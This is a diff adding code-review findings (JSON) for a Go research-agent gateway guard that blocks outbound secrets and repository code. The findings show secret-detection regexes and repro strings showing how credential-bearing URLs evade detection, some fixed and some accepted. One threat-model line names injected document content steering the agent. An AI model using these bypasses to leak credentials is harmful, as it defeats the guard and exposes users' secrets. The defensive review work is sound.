+        "impact": "Long-running MCP server stalls: the long call and every concurrent search hang for seconds to minutes; cancellation of the long call takes effect only after the current file is finished, cancellation of the waiting calls only after they obtain the lock. Lower if queries are bounded upstream (no bound found in tools.go or service.go).",
+        "location": {
+          "file": "internal/research/guard/fragments.go",
+          "line_end": 366,
+          "line_start": 351,
+          "snippet": "for _, a := range anchors {",
+          "symbol": "containsFragment"
+        },
+        "needs_decision": false,
+        "origin": "introduced",
+        "recommendation": "Bound the work of one scan: cap the query length the guard scans (rejecting or truncating per a stated policy), check ctx inside the anchor loop, and run the decorator chain under a deadline so a single call cannot hold the index lock indefinitely.",
+        "repro": {
+          "kind": "test",
+          "language": "go",
+          "sketch": "func TestIndex_LongQueryHonorsDeadline(t *testing.T) {\n\tsrc := memSource{\"big.go\": strings.Repeat(\"func f() { return x + y } // filler line\\n\", 200000)} // ~8 MiB\n\tidx := guard.NewIndex(src, 80)\n\tq := strings.Repeat(\"lorem ipsum dolor sit amet \", 4000) // ~100k chars, no hit\n\tctx, cancel := context.WithTimeout(context.Background(), 200*time.Millisecond)\n\tdefer cancel()\n\tstart := time.Now()\n\t_, _, _ = idx.Find(ctx, q)\n\trequire.Less(t, time.Since(start), time.Second) // expected: bounded work or prompt return on deadline\n}"
+        },
+        "rule": null,
+        "severity": "medium",
+        "spec_ref": "outbound-code-fragment-guard#EC-1",
+        "title": "Fragment scan cost grows with query length, unbounded and under the index lock",
+        "trigger": "A client sends research_web_search with a 40 000-character query (a pasted log or document) in a repository with tens of MiB of tracked text: with minFragment 80 the query yields about 1000 anchors (step 40), each scanned across the full normalized content (up to 64 MiB), i.e. tens of GB of substring search; concurrent searches wait on i.mu.Lock() at fragments.go:202 without honoring their own context."
+      },
+      "reporters": [
+        "edge-case"
+      ],
+      "repro_tests": [
+        "internal/research/guard/fragments_extension_test.go::TestIndex_LongQueryScanHonoursContext",
+        "internal/research/guard/fragments_extension_test.go::TestIndex_LongQueryScanIsBounded"
+      ],
+      "resolution": {
+        "by": "gate",
+        "follow_up": "",
+        "kind": "fixed",
+        "rationale": "",
+        "round": 2
+      },
+      "severity": "medium",
+      "severity_reported": "medium",
+      "status": "FIXED",
+      "verification": {
+        "status": "confirmed",
+        "votes": [
+          {
+            "lens": "independent",
+            "ref": "round-1/triage/f-58b0530bd6eb.independent.json",
+            "verdict": "confirm"
+          }
+        ]
+      }
+    },
+    {
+      "advisory": true,
+      "baseline_state": "absent",
+      "confidence": 0.9,
+      "fingerprint": "5b260c2cd92fac615f3fc78e2d77b06f245e732d145f2092600d8156b53bd850",
+      "first_round": 1,
+      "fix_attempts": 0,
+      "group": "57cc17941dd8",
+      "history": [
+        {
+          "at": "2026-10-11T12:06:53Z",
+          "event": "ingested",
+          "round": 1
+        },
+        {
+          "at": "2026-10-11T12:10:28Z",
+          "detail": "confirmed",
+          "event": "voted",
+          "round": 1
+        },
+        {
+          "at": "2026-10-11T12:36:02Z",
+          "detail": "not-reproduced",
+          "event": "voted",
+          "round": 1
+        },
+        {
+          "at": "2026-10-11T12:52:01Z",
+          "detail": "accepted",
+          "event": "accepted",
+          "round": 2
+        }
+      ],
+      "id": "f-5b260c2cd92f",
+      "last_seen_round": 1,
+      "load_bearing": false,
+      "needs_decision": false,
+      "regression_of": null,
+      "report": {
+        "category": "missing-test",
+        "claim": "The fixture named late-nul.txt holds plain ledgerSource without any NUL byte, so no test checks that a NUL only after the first 8 KiB keeps a file indexed or that the sniff window is bounded.",
+        "confidence": 0.9,
+        "evidence": [
+          {
+            "note": "8 KiB sniff window",
+            "ref": "internal/research/guard/fragments.go:314-320",
+            "role": "missing-guard"
+          },
+          {
+            "note": "",
+            "ref": "internal/research/guard/fragments_test.go:190-202",
+            "role": "test"
+          }
+        ],
+        "impact": "Only the bound of the binary detection is unobserved; skipping a file with an early NUL byte is tested.",
+        "location": {
+          "file": "internal/research/guard/fragments_test.go",
+          "line_end": 194,
+          "line_start": 194,
+          "snippet": "\"late-nul.txt\", ledgerSource,",
+          "symbol": "TestIndex_SkipsBinaryFiles"
+        },
+        "needs_decision": false,
+        "origin": "introduced",
+        "recommendation": "Give the late-NUL fixture an actual NUL byte after 8 KiB and assert that it is still indexed.",
+        "repro": {
+          "kind": "test",
+          "language": "go",
+          "sketch": "src := newMemSource(\"late-nul.txt\", ledgerSource+strings.Repeat(\"x\", 9000)+\"\\x00\")\n// expect Find(frag(ledgerSource, 0, 90)) to hit late-nul.txt"
+        },
+        "rule": "outbound-code-fragment-guard#EC-1",
+        "severity": "low",
+        "spec_ref": "outbound-code-fragment-guard#EC-1",
+        "title": "Binary sniff limit untested; late-nul.txt fixture has no NUL byte",
+        "trigger": "Change isBinary to search the whole content: TestIndex_SkipsBinaryFiles still passes."
+      },
+      "reporters": [
+        "functional"
+      ],
+      "repro_tests": [],
+      "resolution": {
+        "by": "Egor Morozov",
+        "follow_up": "",
+        "kind": "accepted",
+        "rationale": "Accepted by human at verify round 2 (see CP-C report)",
+        "round": 2
+      },
+      "severity": "low",
+      "severity_reported": "low",
+      "status": "ACCEPTED",
+      "verification": {
+        "status": "not-reproduced",
+        "votes": [
+          {
+            "lens": "independent",
+            "ref": "round-1/triage/f-5b260c2cd92f.independent.json",
+            "verdict": "confirm"
+          }
+        ]
+      }
+    },
+    {
+      "advisory": true,
+      "baseline_state": "absent",
+      "confidence": 0.85,
+      "fingerprint": "60c0cef7708d9263137c19f30cdc747c77fd7009120d487e8aa4f2ea1594232a",
+      "first_round": 2,
+      "fix_attempts": 0,
+      "group": "24da36cb13de",
+      "history": [
+        {
+          "at": "2026-10-11T12:49:27Z",
+          "event": "ingested",
+          "round": 2
+        },
+        {
+          "at": "2026-10-11T12:54:29Z",
+          "detail": "internal/research/guard/fragments_round3_test.go::TestIndex_InvalidUTF8AtFileEndDoesNotPanic/latin1_tail_byte, internal/research/guard/fragments_round3_test.go::TestIndex_InvalidUTF8AtFileEndDoesNotPanic/cp1251_tail_byte, internal/research/guard/fragments_round3_test.go::TestIndex_InvalidUTF8AtFileEndDoesNotPanic/two_invalid_tail_bytes, internal/research/guard/fragments_round3_test.go::TestIndex_PropertyRandomByteTailsDoNotPanic",
+          "event": "linked-test",
+          "round": 2
+        },
+        {
+          "at": "2026-10-11T12:54:29Z",
+          "detail": "confirmed by a failing repro test",
+          "event": "voted",
+          "round": 2
+        },
+        {
+          "at": "2026-10-11T13:11:29Z",
+          "event": "fixed",
+          "round": 3
+        }
+      ],
+      "id": "f-60c0cef7708d",
+      "last_seen_round": 2,
+      "load_bearing": false,
+      "needs_decision": false,
+      "regression_of": null,
+      "report": {
+        "category": "encoding-handling",
+        "claim": "occursIn computes the end of a window as pos+utf8.RuneLen(r), but ranging over a string yields utf8.RuneError with width 1 for an invalid byte while RuneLen(RuneError) is 3, so a hash hit whose last rune is an invalid byte in the last two bytes of a file slices past the end of the string and panics.",
+        "confidence": 0.85,
+        "evidence": [
+          {
+            "note": "`for pos, r := range text` gives RuneError of width 1 for each invalid byte",
+            "ref": "internal/research/guard/fragments.go:438",
+            "role": "source"
+          },
+          {
+            "note": "the query is converted with []rune, so its invalid bytes and U+FFFD both become RuneError with the same hash weight",
+            "ref": "internal/research/guard/fragments.go:237",
+            "role": "source"
+          },
+          {
+            "note": "decode the file text the same way as the query, e.g. `fresh.text = normalize(string([]rune(string(data))))`, or in occursIn take the width from the range step (`_, width := utf8.DecodeRuneInString(text[pos:])`) instead of utf8.RuneLen(r)",
+            "ref": "internal/research/guard/fragments.go:347",
+            "role": "missing-guard"
+          },
+          {
+            "note": "panic recovered into the generic internal error",
+            "ref": "internal/mcp/server.go:113-117",
+            "role": "sink"
+          }
+        ],
+        "impact": "The research tool call fails with the generic internal error (the MCP handler recovers the panic, internal/mcp/server.go:113-117) for every query that carries that tail, and the cause in the log is a panic stack instead of a diagnosable error; no data leaves the machine. Low because it needs a non-UTF-8 tracked file and a query that reproduces its tail; higher if a caller outside the MCP handler (CLI command, background job) runs the guard without a recover.",
+        "location": {
+          "file": "internal/research/guard/fragments.go",
+          "line_end": 461,
+          "line_start": 459,
+          "snippet": "if text[from:pos+utf8.RuneLen(r)] == w.text[w.offset[start]:w.offset[start+w.minLen]] {",
+          "symbol": "occursIn"
+        },
+        "needs_decision": false,
+        "origin": "introduced",
+        "recommendation": "Make the file side of the scan use the same rune decoding as the query side (or compute byte positions from the actual decode width), so window ends never exceed the text and invalid bytes compare consistently.",
+        "repro": {
+          "kind": "test",
+          "language": "go",
+          "sketch": "func TestIndex_InvalidUTF8AtFileEndDoesNotPanic(t *testing.T) {\n\tbody := strings.Repeat(\"x\", 100) + \"\\xe9\" // Latin-1 e-acute as the last byte\n\tidx := guard.NewIndex(newMemSource(\"legacy.txt\", body), 80)\n\tquery := strings.Repeat(\"x\", 100) + \"\\uFFFD\"\n\trequire.NotPanics(t, func() {\n\t\t_, _, err := idx.Find(t.Context(), query)\n\t\trequire.NoError(t, err)\n\t})\n}"
+        },
+        "rule": null,
+        "severity": "low",
+        "spec_ref": "outbound-code-fragment-guard#AC-1",
+        "title": "Invalid UTF-8 at the end of a tracked file makes the fragment scan panic",
+        "trigger": "A tracked legacy file in Latin-1 or Windows-1251 whose normalized text ends in a non-ASCII letter, e.g. 100 'x' followed by byte 0xE9. A query whose last 80+ characters are the same text with U+FFFD in place of the byte (pasted from a UTF-8 terminal, or sent by a client as raw cp1251 bytes, which encoding/json turns into one U+FFFD per byte) reaches Index.Find; the query window and the file window hash equally (both map the byte to RuneError), and line 459 evaluates text[21:103] on a 101-byte string: slice bounds out of range."
+      },
+      "reporters": [
+        "edge-case"
+      ],
+      "repro_tests": [
+        "internal/research/guard/fragments_round3_test.go::TestIndex_InvalidUTF8AtFileEndDoesNotPanic/cp1251_tail_byte",
+        "internal/research/guard/fragments_round3_test.go::TestIndex_InvalidUTF8AtFileEndDoesNotPanic/latin1_tail_byte",
+        "internal/research/guard/fragments_round3_test.go::TestIndex_InvalidUTF8AtFileEndDoesNotPanic/two_invalid_tail_bytes",
+        "internal/research/guard/fragments_round3_test.go::TestIndex_PropertyRandomByteTailsDoNotPanic"
+      ],
+      "resolution": {
+        "by": "gate",
+        "follow_up": "",
+        "kind": "fixed",
+        "rationale": "",
+        "round": 3
+      },
+      "severity": "low",
+      "severity_reported": "low",
+      "status": "FIXED",
+      "verification": {
+        "status": "confirmed",
+        "votes": []
+      }
+    },
+    {
+      "advisory": false,
+      "baseline_state": "absent",
+      "confidence": 0.7,
+      "fingerprint": "7683cae65bd32c045cb7ef5f29c28e71986d0cb5af2fab3dbaf6b6616ba8e5b6",
+      "first_round": 1,
+      "fix_attempts": 0,
+      "group": "a2c7c5584668",
+      "history": [
+        {
+          "at": "2026-10-11T12:06:53Z",
+          "event": "ingested",
+          "round": 1
+        },
+        {
+          "at": "2026-10-11T12:36:02Z",
+          "detail": "internal/research/module_doc_test.go::TestModule_PackageCommentNamesGuardInBothLanguages",
+          "event": "linked-test",
+          "round": 1
+        },
+        {
+          "at": "2026-10-11T12:36:02Z",
+          "detail": "confirmed by a failing repro test",
+          "event": "voted",
+          "round": 1
+        },
+        {
+          "at": "2026-10-11T12:49:27Z",
+          "event": "fixed",
+          "round": 2
+        }
+      ],
+      "id": "f-7683cae65bd3",
+      "last_seen_round": 1,
+      "load_bearing": false,
+      "needs_decision": false,
+      "regression_of": null,
+      "report": {
+        "category": "standards-violation",
+        "claim": "The English package comment of internal/research now names the outbound guard, while the Russian line still lists only configuration, providers, router, fetch and tools.",
+        "confidence": 0.7,
+        "evidence": [
+          {
+            "note": "EN line updated, RU line unchanged",
+            "ref": "internal/research/module.go:1-2",
+            "role": "source"
+          },
+          {
+            "note": "All comments and docstrings bilingual: English line first, Russian line second",
+            "ref": "memory-bank/standards/coding-standards.md:33-34",
+            "role": "rule"
+          }
+        ],
+        "impact": "The bilingual comment pair no longer says the same thing; no runtime effect.",
+        "location": {
+          "file": "internal/research/module.go",
+          "line_end": 2,
+          "line_start": 2,
+          "snippet": "// RU: Пакет research собирает модули шлюза исследований: конфигурацию, провайдеров, маршрутизатор, загрузку страниц и инструменты.",
+          "symbol": ""
+        },
+        "needs_decision": false,
+        "origin": "introduced",
+        "recommendation": "Update the Russian line to mention the outbound guard.",
+        "repro": {
+          "kind": "none",
+          "language": "",
+          "sketch": ""
+        },
+        "rule": "standards/coding-standards.md#comments",
+        "severity": "low",
+        "spec_ref": null,
+        "title": "Russian package comment not updated with the English one",
+        "trigger": "Read internal/research/module.go lines 1-2."
+      },
+      "reporters": [
+        "functional"
+      ],
+      "repro_tests": [
+        "internal/research/module_doc_test.go::TestModule_PackageCommentNamesGuardInBothLanguages"
+      ],
+      "resolution": {
+        "by": "gate",
+        "follow_up": "",
+        "kind": "fixed",
+        "rationale": "",
+        "round": 2
+      },
+      "severity": "low",
+      "severity_reported": "low",
+      "status": "FIXED",
+      "verification": {
+        "status": "confirmed",
+        "votes": []
+      }
+    },
+    {
+      "advisory": false,
+      "baseline_state": "new",
+      "confidence": 0.75,
+      "fingerprint": "933f688dde417e178abeb7ef3fbf4735e0402bfc62dc8419855d1722d4d70c7d",
+      "first_round": 1,
+      "fix_attempts": 0,
+      "group": "90df2cf52c08",
+      "history": [
+        {
+          "at": "2026-10-11T12:06:53Z",
+          "event": "ingested",
+          "round": 1
+        },
+        {
+          "at": "2026-10-11T12:10:28Z",
+          "detail": "confirmed",
+          "event": "voted",
+          "round": 1
+        },
+        {
+          "at": "2026-10-11T12:20:37Z",
+          "detail": "deferred",
+          "event": "accepted",
+          "round": 1
+        }
+      ],
+      "id": "f-933f688dde41",
+      "last_seen_round": 1,
+      "load_bearing": false,
+      "needs_decision": true,
+      "regression_of": null,
+      "report": {
+        "category": "ambiguous-criterion",
+        "claim": "Readings differ on what counts as a secret in a URL query string: (a) only strings a default rule matches, which the code implements (vendor-prefixed tokens, userinfo credentials, quoted assignments), or (b) gitleaks-style detection that also flags unquoted parameter assignments such as ?api_key=<value> or ?client_secret=<value>, and unprefixed provider keys such as sk-proj-/sk-ant-; under reading (b) the guard lets these URLs and queries through.",
+        "confidence": 0.75,
+        "evidence": [
+          {
+            "note": "value must be enclosed in quotes",
+            "ref": "internal/research/guard/secrets.go:29",
+            "role": "missing-guard"
+          },
+          {
+            "note": "raw and decoded URL scanned only with the default rules",
+            "ref": "internal/research/guard/guard.go:92-96",
+            "role": "sink"
+          },
+          {
+            "note": "gitleaks-style rule",
+            "ref": "memory-bank/intents/researcher-agent/units/research-gateway/stories/outbound-secret-guard.md:21",
+            "role": "spec"
+          },
+          {
+            "note": "plan lists the generic assignment with a quoted value",
+            "ref": "memory-bank/bolts/research-gateway-guard/vc-01-plan.md:115-116",
+            "role": "spec"
+          }
+        ],
+        "impact": "Under reading (b), a key passed as a plain query parameter, the common way to authenticate to a web API, goes to the fetched host and the request log of any intermediary; under reading (a) the behavior is as planned. The bolt owner decides whether the rule set must cover unquoted assignments.",
+        "location": {
+          "file": "internal/research/guard/secrets.go",
+          "line_end": 29,
+          "line_start": 29,
+          "snippet": "{\"generic-secret-assignment\", `(?i)\\b(?:api[_-]?key|secret|token|passwd|password)\\w*[\"']?\\s*[:=]\\s*[\"'][^\"'\\s]{20,}[\"']`},",
+          "symbol": "DefaultRules"
+        },
+        "needs_decision": true,
+        "origin": "introduced",
+        "recommendation": "Have the bolt owner choose the reading; under (b) extend the rule set with an unquoted key=value assignment rule bounded by length (and optionally entropy) and with the provider key prefixes the project itself uses.",
+        "repro": {
+          "kind": "test",
+          "language": "go",
+          "sketch": "func TestCheckFetch_UnquotedKeyParameterRejected(t *testing.T) {\n\tg := newGuard(t, newMemSource(), 80, guard.Settings{})\n\terr := g.CheckFetch(t.Context(), \"https://api.example.test/v1/items?api_key=\"+\"Zx9Qw3Er5Ty7Ui1Op2As4Df6Gh8\")\n\tvar v *guard.Violation\n\trequire.ErrorAs(t, err, &v)\n\tassert.Equal(t, guard.ReasonSecretDetected, v.Reason)\n}"
+        },
+        "rule": "outbound-secret-guard#AC-3",
+        "severity": "medium",
+        "spec_ref": "outbound-secret-guard#AC-3",
+        "title": "Unquoted key=value secrets, the usual query-string form, are not detected",
+        "trigger": "research_fetch with url `https://api.example.test/v1/items?api_key=Zx9Qw3Er5Ty7Ui1Op2As4Df6Gh8`: the generic rule requires an opening quote before the value, no vendor rule matches, CheckFetch returns nil and the fetch is made; reading (b) expects `fetch rejected: secret-detected:<rule>`."
+      },
+      "reporters": [
+        "functional"
+      ],
+      "repro_tests": [],
+      "resolution": {
+        "by": "Egor Morozov",
+        "follow_up": "Decision by human at round 1: fix in round 2 (tests, then implementation); re-verified by round 2 verifiers",
+        "kind": "deferred",
+        "rationale": "Open decision resolved as fix; tracked in round 2",
+        "round": 1
+      },
+      "severity": "medium",
+      "severity_reported": "medium",
+      "status": "ACCEPTED",
+      "verification": {
+        "status": "confirmed",
+        "votes": [
+          {
+            "lens": "independent",
+            "ref": "round-1/triage/f-933f688dde41.independent.json",
+            "verdict": "confirm"
+          }
+        ]
+      }
+    },
+    {
+      "advisory": true,
+      "baseline_state": "absent",
+      "confidence": 0.85,
+      "fingerprint": "9678bf567bf4cad83384ed3becba015670f90a8bd53211f3109e2c232696cca7",
+      "first_round": 1,
+      "fix_attempts": 0,
+      "group": "7af0a719e8a7",
+      "history": [
+        {
+          "at": "2026-10-11T12:06:53Z",
+          "event": "ingested",
+          "round": 1
+        },
+        {
+          "at": "2026-10-11T12:10:28Z",
+          "detail": "confirmed",
+          "event": "voted",
+          "round": 1
+        },
+        {
+          "at": "2026-10-11T12:36:02Z",
+          "detail": "not-reproduced",
+          "event": "voted",
+          "round": 1
+        },
+        {
+          "at": "2026-10-11T12:52:02Z",
+          "detail": "accepted",
+          "event": "accepted",
+          "round": 2
+        }
+      ],
+      "id": "f-9678bf567bf4",
+      "last_seen_round": 1,
+      "load_bearing": false,
+      "needs_decision": false,
+      "regression_of": null,
+      "report": {
+        "category": "missing-test",
+        "claim": "No test drives a request cancellation during the provider call with an observer registered, so the Outcome{Reason: cancelled, Called: true} report and the errors.Join of call and observer errors are unobserved.",
+        "confidence": 0.85,
+        "evidence": [
+          {
+            "note": "observeAttempt branch for callErr with Called",
+            "ref": "internal/research/router/router.go:322-331",
+            "role": "missing-guard"
+          },
+          {
+            "note": "no cancellation case",
+            "ref": "internal/research/router/observer_test.go:56-181",
+            "role": "test"
+          }
+        ],
+        "impact": "A regression would drop the audit line of a provider call that happened before the client cancelled; the main served/failed/rejected paths are tested.",
+        "location": {
+          "file": "internal/research/router/router.go",
+          "line_end": 350,
+          "line_start": 350,
+          "snippet": "return provider.Response{}, Outcome{Reason: ReasonCancelled, Called: true}, 0, fmt.Errorf(\"search with provider %s: %w\", desc.ID, cerr)",
+          "symbol": "attempt"
+        },
+        "needs_decision": false,
+        "origin": "introduced",
+        "recommendation": "Add a router test that cancels during the provider call and asserts the observed outcome and the returned error.",
+        "repro": {
+          "kind": "test",
+          "language": "go",
+          "sketch": "// provider double cancels the request context inside Search; assert one observer call with Outcome{Reason: \"cancelled\", Called: true} and that Route returns context.Canceled."
+        },
+        "rule": "router-hooks#AC-2",
+        "severity": "low",
+        "spec_ref": "router-hooks#AC-2",
+        "title": "Observation of a cancelled provider attempt is untested",
+        "trigger": "Remove the observation of cancelled attempts (observeAttempt returning nil for every callErr): all mapped tests still pass, and a cancelled external call loses its audit line."
+      },
+      "reporters": [
+        "functional"
+      ],
+      "repro_tests": [],
+      "resolution": {
+        "by": "Egor Morozov",
+        "follow_up": "",
+        "kind": "accepted",
+        "rationale": "Accepted by human at verify round 2 (see CP-C report)",
+        "round": 2
+      },
+      "severity": "low",
+      "severity_reported": "low",
+      "status": "ACCEPTED",
+      "verification": {
+        "status": "not-reproduced",
+        "votes": [
+          {
+            "lens": "independent",
+            "ref": "round-1/triage/f-9678bf567bf4.independent.json",
+            "verdict": "confirm"
+          }
+        ]
+      }
+    },
+    {
+      "advisory": true,
+      "baseline_state": "absent",
+      "confidence": 0.9,
+      "fingerprint": "9fe1407d50c18a0bed3efd659e3b1080894de7fb284f955305fbd46f208f28df",
+      "first_round": 2,
+      "fix_attempts": 0,
+      "group": "23605c2b3391",
+      "history": [
+        {
+          "at": "2026-10-11T12:49:27Z",
+          "event": "ingested",
+          "round": 2
+        },
+        {
+          "at": "2026-10-16T00:53:51Z",
+          "detail": "accepted",
+          "event": "accepted",
+          "round": 4
+        }
+      ],
+      "id": "f-9fe1407d50c1",
+      "last_seen_round": 2,
+      "load_bearing": false,
+      "needs_decision": false,
+      "regression_of": null,
+      "report": {
+        "category": "false-claim",
+        "claim": "vc-03 notes (Decisions) state that a list error of the index 'is returned and is not a verdict (ErrViolation does not match)' and (Files Changed) that there are twelve default rules, while CheckQuery now returns a *Violation guard-unavailable on index failure and DefaultRules has thirteen rules.",
+        "confidence": 0.9,
+        "evidence": [
+          {
+            "note": "claim: list error is not a verdict",
+            "ref": "memory-bank/bolts/research-gateway-guard/vc-03-implementation-notes.md:40",
+            "role": "spec"
+          },
+          {
+            "note": "claim: twelve default rules",
+            "ref": "memory-bank/bolts/research-gateway-guard/vc-03-implementation-notes.md:20",
+            "role": "spec"
+          },
+          {
+            "note": "index failure becomes a Violation",
+            "ref": "internal/research/guard/guard.go:96-106",
+            "role": "sink"
+          },
+          {
+            "note": "thirteen rule specs",
+            "ref": "internal/research/guard/secrets.go:48-60",
+            "role": "sink"
+          }
+        ],
+        "impact": "The notes are the documented contract for the rate-limits bolt and the human reviewer; the stale lines contradict the round-1 fix section of the same file. No behavior impact.",
+        "location": {
+          "file": "internal/research/guard/guard.go",
+          "line_end": 105,
+          "line_start": 105,
+          "snippet": "return &Violation{Reason: ReasonUnavailable}",
+          "symbol": "CheckQuery"
+        },
+        "needs_decision": false,
+        "origin": "introduced",
+        "recommendation": "Update the Files Changed and Decisions sections of the notes to the round-1 behavior (guard-unavailable, thirteen rules, repository-root listing, rolling-hash matching).",
+        "repro": {
+          "kind": "none",
+          "language": "",
+          "sketch": ""
+        },
+        "rule": null,
+        "severity": "low",
+        "spec_ref": null,
+        "title": "Implementation notes still state the index error is not a verdict",
+        "trigger": "Fragment index List fails with a live context: guard.go returns &Violation{Reason: ReasonUnavailable}, which matches ErrViolation, contrary to vc-03-implementation-notes.md:40; secrets.go:48-60 defines 13 rules, contrary to vc-03-implementation-notes.md:20."
+      },
+      "reporters": [
+        "functional"
+      ],
+      "repro_tests": [],
+      "resolution": {
+        "by": "Egor Morozov",
+        "follow_up": "",
+        "kind": "accepted",
+        "rationale": "Stale implementation notes corrected in vc-03",
+        "round": 4
+      },
+      "severity": "low",
+      "severity_reported": "low",
+      "status": "ACCEPTED",
+      "verification": {
+        "status": "unverified",
+        "votes": []
+      }
+    },
+    {
+      "advisory": false,
+      "baseline_state": "absent",
+      "confidence": 0.8,
+      "fingerprint": "aac97bd9c236b9c14a49ef6c840794fbce695d6cdef333bbf7b10f101407725a",
+      "first_round": 1,
+      "fix_attempts": 0,
+      "group": "8d4b8bcfe12d",
+      "history": [
+        {
+          "at": "2026-10-11T12:06:53Z",
+          "event": "ingested",
+          "round": 1
+        },
+        {
+          "at": "2026-10-11T12:10:28Z",
+          "detail": "confirmed",
+          "event": "voted",
+          "round": 1
+        },
+        {
+          "at": "2026-10-11T12:36:02Z",
+          "detail": "internal/research/guard/secrets_extension_test.go::TestDetector_AllowlistMatchesSecretValueOnly, internal/research/guard/secrets_extension_test.go::TestDetector_AllowlistMatchingTheValueSuppressesURLCredentials",
+          "event": "linked-test",
+          "round": 1
+        },
+        {
+          "at": "2026-10-11T12:49:27Z",
+          "event": "fixed",
+          "round": 2
+        }
+      ],
+      "id": "f-aac97bd9c236",
+      "last_seen_round": 1,
+      "load_bearing": false,
+      "needs_decision": false,
+      "regression_of": null,
+      "report": {
+        "attack": {
+          "attacker": "content of a retrieved document or a session steered to build such a URL; also accidental use",
+          "gain": "a URL userinfo password reaches the fetched host or provider despite the guard"
+        },
+        "category": "parser-differential",
+        "claim": "Detector.allowed tests an allow-list pattern against the entire rule match, and the url-credentials rule's host part `[^\\s/]+` greedily absorbs the query string, so a documented hash allow-list pattern that matches a commit id in the query suppresses detection of the password in the userinfo.",
+        "confidence": 0.8,
+        "evidence": [
+          {
+            "note": "fetch URL (raw and percent-decoded) passed to Scan",
+            "ref": "internal/research/guard/guard.go:92-93",
+            "role": "source"
+          },
+          {
+            "note": "url-credentials pattern; host part `[^\\s/]+` includes `?query` text",
+            "ref": "internal/research/guard/secrets.go:28",
+            "role": "rule"
+          },
+          {
+            "note": "the allow-list decision is taken on the whole match instead of on the secret part",
+            "ref": "internal/research/guard/secrets.go:55-56",
+            "role": "missing-guard"
+          },
+          {
+            "note": "unanchored allow-list pattern matched anywhere in the span",
+            "ref": "internal/research/guard/secrets.go:68",
+            "role": "sink"
+          },
+          {
+            "note": "documented allow-list pattern is unanchored `[0-9a-f]{40}`",
+            "ref": "internal/research/guard/module_test.go:139",
+            "role": "test"
+          }
+        ],
+        "impact": "A plain password in URL userinfo leaves the machine to the fetched host or a search provider whenever the same URL carries text matched by an allow-list entry. Low because it needs an allow-list entry and allow-listed text after the host without a slash; tokens with their own specific rule (GitHub, GitLab, ...) are still caught by that rule. Higher if broad unanchored allow-list entries such as 'EXAMPLE' are common in configs.",
+        "location": {
+          "file": "internal/research/guard/secrets.go",
+          "line_end": 72,
+          "line_start": 66,
+          "snippet": "if pattern.MatchString(match) {",
+          "symbol": "allowed"
+        },
+        "needs_decision": false,
+        "origin": "introduced",
+        "recommendation": "Apply the allow-list to the secret-bearing part of a match (a capture group per rule) or require it to match the whole match, and stop the url-credentials host part at `?` and `#`.",
+        "repro": {
+          "kind": "test",
+          "language": "go",
+          "sketch": "func TestDetector_AllowlistDoesNotHideUserinfoPassword(t *testing.T) {\n\td := guard.NewDetector(guard.DefaultRules(), []*regexp.Regexp{regexp.MustCompile(`[0-9a-f]{40}`)})\n\tid, found := d.Scan(\"https://deploy:Pr0dDbPassw0rd!@git.example.com?ref=0123456789abcdef0123456789abcdef01234567\")\n\tassert.True(t, found)\n\tassert.Equal(t, \"url-credentials\", id)\n}"
+        },
+        "rule": "CWE-436",
+        "severity": "low",
+        "spec_ref": "outbound-secret-guard#EC-1",
+        "title": "Allow-list matched against whole greedy rule span hides URL credentials",
+        "trigger": "With the documented allow-list `[0-9a-f]{40}` (module_test.go:139), research_fetch or a search is called with `https://deploy:Pr0dDbPassw0rd!@git.example.com?ref=0123456789abcdef0123456789abcdef01234567`. The url-credentials match spans `https://deploy:Pr0dDbPassw0rd!@git.example.com?ref=<sha>`; `[0-9a-f]{40}` matches inside it, allowed() returns true, no other rule matches the plain password, Scan returns found=false and the URL is fetched; expected: rejection with secret-detected:url-credentials."
+      },
+      "reporters": [
+        "security"
+      ],
+      "repro_tests": [
+        "internal/research/guard/secrets_extension_test.go::TestDetector_AllowlistMatchesSecretValueOnly",
+        "internal/research/guard/secrets_extension_test.go::TestDetector_AllowlistMatchingTheValueSuppressesURLCredentials"
+      ],
+      "resolution": {
+        "by": "gate",
+        "follow_up": "",
+        "kind": "fixed",
+        "rationale": "",
+        "round": 2
+      },
+      "severity": "low",
+      "severity_reported": "low",
+      "status": "FIXED",
+      "verification": {
+        "status": "confirmed",
+        "votes": [
+          {
+            "lens": "independent",
+            "ref": "round-1/triage/f-aac97bd9c236.independent.json",
+            "verdict": "confirm"
+          }
+        ]
+      }
+    },
+    {
+      "advisory": true,
+      "baseline_state": "absent",
+      "confidence": 0.7,
+      "fingerprint": "b32944c7ee5b4e1409d692d4d81a6912b4507fbae37f216e0cfaa88233963cc9",
+      "first_round": 2,
+      "fix_attempts": 0,
+      "group": "207759bcd257",
+      "history": [
+        {
+          "at": "2026-10-11T12:49:27Z",
+          "event": "ingested",
+          "round": 2
+        },
+        {
+          "at": "2026-10-11T12:54:29Z",
+          "detail": "internal/research/guard/fragments_round3_test.go::TestCheckQuery_NotARepositoryWarnsOnce",
+          "event": "linked-test",
+          "round": 2
+        },
+        {
+          "at": "2026-10-11T12:54:29Z",
+          "detail": "confirmed by a failing repro test",
+          "event": "voted",
+          "round": 2
+        },
+        {
+          "at": "2026-10-11T13:11:29Z",
+          "event": "fixed",
+          "round": 3
+        }
+      ],
+      "id": "f-b32944c7ee5b",
+      "last_seen_round": 2,
+      "load_bearing": false,
+      "needs_decision": false,
+      "regression_of": null,
+      "report": {
+        "category": "silent-failure",
+        "claim": "When `git rev-parse --show-toplevel` reports 'not a git repository', List returns an empty list without any log entry, so the fragment guard protects nothing and neither the operator nor the startup announcement says so. Hidden condition: workspace above the repositories (multi-root IDE workspace, server started in ~/work).",
+        "confidence": 0.7,
+        "evidence": [
+          {
+            "note": "not-a-repository becomes an empty list",
+            "ref": "internal/research/guard/fragments.go:62-64",
+            "role": "source"
+          },
+          {
+            "note": "log once at warn when the index has no tracked files, e.g. in refresh: `if len(paths) == 0 && !i.warnedEmpty { slog warn \"research guard: no tracked files, fragment scan inactive\" }`",
+            "ref": "internal/research/guard/guard.go:95-110",
+            "role": "missing-guard"
+          },
+          {
+            "note": "warn: Recoverable issues, degraded behavior, retries",
+            "ref": "memory-bank/standards/coding-standards.md:146",
+            "role": "rule"
+          }
+        ],
+        "impact": "Verbatim code from the repositories under the workspace reaches providers while the operator assumes the guard is active. Info because outside a repository there are by definition no tracked files (documented at fragments.go:55-58); the gap is the missing signal ('warn: recoverable issues, degraded behavior').",
+        "location": {
+          "file": "internal/research/guard/fragments.go",
+          "line_end": 64,
+          "line_start": 62,
+          "snippet": "if errors.Is(err, errNotRepository) {",
+          "symbol": "List"
+        },
+        "needs_decision": false,
+        "origin": "introduced",
